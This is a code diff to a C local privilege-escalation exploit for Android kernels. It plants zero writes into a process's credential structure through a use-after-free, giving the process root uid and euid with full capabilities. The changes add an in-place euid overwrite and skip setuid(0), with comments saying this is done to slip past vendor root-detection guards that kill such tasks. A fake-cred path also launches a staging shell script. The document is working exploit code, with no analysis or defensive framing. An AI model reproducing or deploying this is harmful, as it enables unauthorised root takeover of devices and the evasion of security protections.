@@ -16,9 +16,11 @@
  * Two endgames:
  *
  *   default / shell / verify
- *     One zero write to the child's real cred clears uid/gid.  The child
- *     calls setuid(0) and execs sh -> uid 0 in u:r:shell:s0.  This is a
- *     shell-domain root with only the bounding-set capabilities.
+ *     Two in-place zero writes to the child's real cred: uid/gid, then
+ *     euid/egid.  The child wakes already root, skips setuid(0) (vendor
+ *     credential guards kill that transition), and execs sh -> uid 0 in
+ *     u:r:shell:s0 with the full capability set that execve gives euid 0.
+ *     The saved uid stays 2000, so resuid reads 0/0/2000.
  *
  *   fake
  *     Point task->cred at a fake full-capability cred in the reclaimed
@@ -662,6 +664,17 @@ static int selfcheck_profile(void)
     CHECK(CRED_UID_OFF == 4 || CRED_UID_OFF == 8,
           "cred_uid_off %#llx is the cred.usage width (4 or 8)",
           (unsigned long long)CRED_UID_OFF);
+    /*
+     * The endgame zeroes uid/gid and then euid/egid with two 8-byte writes.
+     * struct cred always has uid, gid, suid, sgid between them, so the
+     * effective word is the real one plus 0x10 on both the 6.1 (usage 4)
+     * and the 6.6 (usage 8) layout.  If a future layout breaks that, the
+     * euid write lands on suid/sgid and the child wakes with euid 2000.
+     */
+    CHECK(CRED_EUID_OFF == CRED_UID_OFF + 0x10,
+          "cred_euid_off %#llx == cred_uid_off %#llx + 0x10",
+          (unsigned long long)CRED_EUID_OFF,
+          (unsigned long long)CRED_UID_OFF);
     CHECK(FAKE_CRED_OFF == 0x18,
           "fake_cred_off %#llx == 0x18", (unsigned long long)FAKE_CRED_OFF);
     CHECK(FAKE_CAPS_OFF >= 0x28,
@@ -727,6 +740,8 @@ struct child_report
     int uid, euid;
     int setuid_ret, setuid_errno;
     int ruid, reuid, rsuid;
+    /* 1 when the plant already set euid, so no setuid(0) was issued. */
+    int skipped;
 };
 
 static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;static _Atomic int g_exec_tid, g_target_tgid;
@@ -987,12 +1002,13 @@ static void logf(const char *fmt, ...)
     }
 }
 
-/* Real uid as seen through /proc.  The zero plant writes cred->uid; reading
- * it back is the only way to know the stale rb_erase actually ran on the
+/* One Uid:/Gid: field as seen through /proc (0=real, 1=effective,
+ * 2=saved, 3=fs).  The zero plant writes the cred word in place; reading it
+ * back is the only way to know the stale rb_erase actually ran on the
  * payload, because a later reclaim of the same page can make run_plant()
  * report success even when the write happened before the payload was in
  * place. */
-static int proc_uid(pid_t pid)
+static int proc_id(pid_t pid, const char *key, int idx)
 {
     char path[64], buf[512];
     int fd, n;
@@ -1007,13 +1023,20 @@ static int proc_uid(pid_t pid)
     if (n <= 0)
         return -1;
     buf[n] = 0;
-    p = strstr(buf, "\nUid:");
+    p = strstr(buf, key);
     if (!p)
         return -1;
-    p += 5;
-    while (*p == ' ' || *p == '\t')
-        p++;
-    return atoi(p);
+    p += strlen(key);
+    for (int i = 0; i <= idx; i++)
+    {
+        while (*p == ' ' || *p == '\t')
+            p++;
+        if (i == idx)
+            return atoi(p);
+        while (*p >= '0' && *p <= '9')
+            p++;
+    }
+    return -1;
 }
 
 static int wr(const char *p, const char *s)
@@ -1141,14 +1164,26 @@ static void enable_events(void)
     for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
     {
         char path[192], cmd[128], val[16];
+        int seen;
 
         snprintf(cmd, sizeof(cmd), "enable_event:kmem:%s\n", evs[i]);
         wr(TR "/events/kmem/rss_stat/trigger", cmd);
         snprintf(path, sizeof(path), TR "/events/kmem/%s/enable", evs[i]);
-        if (rd_file(path, val, sizeof(val)) > 0 && val[0] == '1')
+        seen = rd_file(path, val, sizeof(val));
+        if (seen > 0 && val[0] == '1')
             continue;
         wr(path, "1");
-        if (rd_file(path, val, sizeof(val)) <= 0 || val[0] != '1')
+        seen = rd_file(path, val, sizeof(val));
+        /*
+         * Only a readable "not 1" proves the event is off.  tracefs creates
+         * `enable` 0440 root on vendor builds and the exploit runs as the
+         * shell uid, so a denied read is the normal case, not a disabled
+         * event: warn only when the value could be read and is wrong.  The
+         * false warning here used to be reported as `trace_event_disabled`
+         * even though the rss_stat trigger had enabled the events and the
+         * capture worked.
+         */
+        if (seen > 0 && val[0] != '1')
             logf("[!] kmem:%s is not enabled (%s); captures that need it "
                  "will read nothing\n", evs[i], path);
     }
@@ -3734,29 +3769,44 @@ static int wait_child_main(const char *mode, int samsung)
         {
             char *const av[] = {(char *)"sh",
                                 (char *)"/data/local/tmp/ksu_stage.sh", NULL};
-            long sg, su;
+            long sg = 0, su = 0;
             uid_t ru = 0, eu = 0, suid = 0;
-            int se;
+            int se = 0;
 
-            errno = 0;
-            sg = syscall(SYS_setresgid, 0, 0, 0);
-            se = errno;
-            logf("[fake] worker setresgid(0)=%ld errno=%d\n", sg, se);
-            errno = 0;
-            su = syscall(SYS_setuid, 0);
-            se = errno;
+            /*
+             * The fake cred already carries uid=euid=0 and the full
+             * capability set, so the worker is root on its first
+             * instruction.  Issuing setresgid/setuid here would only ask a
+             * vendor credential guard to look at a task whose uid was
+             * planted, which is what we are avoiding (see the zero path).
+             */
+            if (rep.euid != 0)
+            {
+                errno = 0;
+                sg = syscall(SYS_setresgid, 0, 0, 0);
+                se = errno;
+                logf("[fake] worker setresgid(0)=%ld errno=%d\n", sg, se);
+                errno = 0;
+                su = syscall(SYS_setuid, 0);
+                se = errno;
+            }
+            else
+            {
+                logf("[fake] worker already uid=0 euid=0; no setuid\n");
+            }
             getresuid(&ru, &eu, &suid);
             rep.setuid_ret = (int)su;
             rep.setuid_errno = se;
             rep.ruid = (int)ru;
             rep.reuid = (int)eu;
             rep.rsuid = (int)suid;
+            rep.skipped = rep.euid == 0;
             (void)write(4, &rep, sizeof(rep));
             close(4);
-            logf("[fake] worker setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+            logf("[fake] worker setuid(0)=%d errno=%d resuid=%d/%d/%d%s\n",
                  rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid,
-                 rep.rsuid);
-            if (su != 0)
+                 rep.rsuid, rep.skipped ? " (planted)" : "");
+            if (su != 0 || rep.reuid != 0)
                 _exit(4);
             if (samsung)
             {
@@ -3794,21 +3844,38 @@ static int wait_child_main(const char *mode, int samsung)
     }
 
     /*
-     * Normalize gid before uid and before the fake/KSU branch, so the
-     * worker always starts with uid and gid 0.  Plant 1 of mode 0 leaves
-     * egid 2000; the fake cred instead carries the full capability set.
-     * A gid change to 0 from a non-zero gid would otherwise drop the
-     * capability sets across execve() via cap_bprm's setgid downgrade.
+     * The zero plant writes uid/gid and then euid/egid in place, so the
+     * child wakes with the state setuid(0) would have produced: uid 0,
+     * euid 0, saved uid still 2000.  It execs directly.  No credential
+     * syscall is issued on purpose: vendor root guards (BBK secureguard and
+     * relatives) hook setuid/sys_exit and kill the task when a non-root
+     * caller raises its effective uid, and the kill is silent (the parent
+     * sees exit status 0, no report).  The planted euid also gives execve
+     * the full capability set through handle_privileged_root().
+     *
+     * The fallback is only for a build whose euid write did not land; the
+     * parent retries it, so euid is normally already 0 here.
      */
-    errno = 0;
+    if (rep.euid != 0)
     {
-        long sg = syscall(SYS_setresgid, 0, 0, 0);
+        errno = 0;
+        {
+            long sg = syscall(SYS_setresgid, 0, 0, 0);
 
-        logf("[child] setresgid(0)=%ld errno=%d\n", sg, errno);
+            logf("[child] setresgid(0)=%ld errno=%d\n", sg, errno);
+        }
+        errno = 0;
+        rep.setuid_ret = (int)syscall(SYS_setuid, 0);
+        rep.setuid_errno = errno;
+        logf("[!] euid plant missed; fell back to setuid(0)\n");
     }
-    errno = 0;
-    rep.setuid_ret = (int)syscall(SYS_setuid, 0);
-    rep.setuid_errno = errno;
+    else
+    {
+        rep.setuid_ret = 0;
+        rep.setuid_errno = 0;
+        rep.skipped = 1;
+        logf("[child] already uid=0 euid=0; no setuid(0)\n");
+    }
     {
         uid_t ru = 0, eu = 0, su = 0;
 
@@ -3819,11 +3886,12 @@ static int wait_child_main(const char *mode, int samsung)
     }
     (void)write(4, &rep, sizeof(rep));
     close(4);
-    logf("[child] setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
-         rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid);
-    if (rep.setuid_ret != 0 || rep.reuid != 0)
+    logf("[child] setuid(0)=%d errno=%d resuid=%d/%d/%d%s\n",
+         rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid,
+         rep.skipped ? " (planted)" : "");
+    if (rep.reuid != 0)
     {
-        logf("[-] setuid(0) failed; not running a shell\n");
+        logf("[-] not euid 0; not running a shell\n");
         _exit(4);
     }
 
@@ -4163,40 +4231,67 @@ int main(int argc, char **argv)
 
     if (!g_fake_stage)
     {
-        struct plant_res r;
-        int landed = 0;
-
-        for (int a = 0; a < 6 && !landed; a++)
+        /*
+         * Two zero words, both written into the child's live cred while it
+         * is blocked on the go pipe:
+         *
+         *   cred+uid_off  -> uid, gid
+         *   cred+euid_off -> euid, egid
+         *
+         * The second write is what lets the child skip setuid(0).  A vendor
+         * credential guard (BBK secureguard family) kills the task on the
+         * syscall exit when a uid-2000 caller raises euid to 0; the kill is
+         * silent, so the run looks like a plant failure (`child report
+         * missing`, `child exit status=0`).  Writing euid in place is the
+         * same primitive as the uid write and no syscall observes it.
+         */
+        const struct
         {
-            int uid;
+            unsigned long long off;
+            const char *what;
+            int idx;
+        } stages[] = {
+            {CRED_UID_OFF, "uid", 0},
+            {CRED_EUID_OFF, "euid", 1},
+        };
 
-            memset(&r, 0, sizeof(r));
-            logf("[+] plant attempt %d/6\n", a + 1);
-            /* Same reason as the permissive path: each attempt needs empty
-             * queues, otherwise phase 1 fills them and the burst is all
-             * EAGAIN. */
-            pool_reset();
-            run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
-            if (!r.ok)
-                continue;
-            /*
-             * run_plant() only proves that the victim slab was reclaimed and
-             * the target reaped; it cannot prove the stale rb_erase ran on
-             * the payload.  If the free lands after the phase-1 burst, the
-             * page is reclaimed again after the zombie, i.e. after the
-             * erase already passed.  The child's uid is the ground truth,
-             * so retry the whole plant until the write actually lands.
-             */
-            uid = proc_uid(C);
-            if (uid == 0)
+        for (unsigned s = 0; s < sizeof(stages) / sizeof(stages[0]); s++)
+        {
+            struct plant_res r;
+            int landed = 0;
+
+            for (int a = 0; a < 6 && !landed; a++)
             {
-                landed = 1;
-                break;
+                int id;
+
+                memset(&r, 0, sizeof(r));
+                logf("[+] %s plant attempt %d/6\n", stages[s].what, a + 1);
+                /* Fresh queues per attempt: the previous attempt's payloads
+                 * are dead weight, and a burst that starts inside full
+                 * queues sends only EAGAIN and can never reclaim. */
+                pool_reset();
+                run_plant(R + stages[s].off, 1, 0, &r, raw);
+                if (!r.ok)
+                    continue;
+                /*
+                 * run_plant() only proves the victim slab was reclaimed; a
+                 * late free can recycle the page after the burst, so the
+                 * erase already passed.  /proc is the ground truth for both
+                 * words, and a missed one is retried.
+                 */
+                id = proc_id(C, "\nUid:", stages[s].idx);
+                if (id == 0)
+                {
+                    landed = 1;
+                    break;
+                }
+                logf("[!] %s plant %d left child %s=%d; retrying\n",
+                     stages[s].what, a + 1, stages[s].what, id);
             }
-            logf("[!] plant %d left child uid=%d; retrying\n", a + 1, uid);
+            if (!landed)
+                park_forever(stages[s].idx ? "no euid plant"
+                                           : "no successful plant");
         }
-        if (!landed)
-            park_forever("no successful plant");
     }
     else
     {
@@ -4272,15 +4367,19 @@ int main(int argc, char **argv)
         close(st_fd);
         if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
         {
-            logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+            logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d "
+                 "resuid=%d/%d/%d\n",
                  rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
                  rep.ruid, rep.reuid, rep.rsuid);
-            if (rep.setuid_ret != 0 || rep.reuid != 0)
+            if (rep.skipped)
+                logf("[+] setuid(0) not issued: euid was planted\n");
+            if (rep.reuid != 0)
                 logf("[!] child did not reach euid 0\n");
         }
         else
         {
-            logf("[!] child report missing (n=%zd)\n", rn);
+            logf("[!] child report missing (n=%zd); the child died before it "
+                 "could report\n", rn);
         }
     }
 
